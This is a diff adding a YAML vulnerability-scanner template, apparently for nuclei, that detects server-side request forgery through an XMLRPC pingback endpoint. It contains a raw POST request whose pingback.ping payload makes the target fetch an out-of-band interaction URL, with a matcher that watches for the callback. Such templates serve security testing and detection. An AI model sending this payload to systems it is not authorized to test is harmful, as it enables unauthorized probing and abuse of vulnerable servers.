@@ -1,0 +1,50 @@
+id: xmlrpc-pingback-ssrf
+name: XMLRPC Pingback SSRF
+author: geeknik
+severity: high
+description: XMLRPC Pingback leads to SSRF.
+tags:
+- xmlrpc
+- hackerone
+- ssrf
+- generic
+- vuln
+- nuclei
+references:
+- https://hackerone.com/reports/406387
+info:
+  cwe-id: CWE-918
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /xmlrpc/pingback HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+
+
+    <?xml version="1.0" encoding="UTF-8"?>
+
+    <methodCall>
+
+    <methodName>pingback.ping</methodName>
+
+    <params>
+
+    <param>
+
+    <value>http://{{interactsh-url}}</value>
+
+    </param>
+
+    </params>
+
+    </methodCall>'
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: interactsh_protocol
+    words:
+    - http
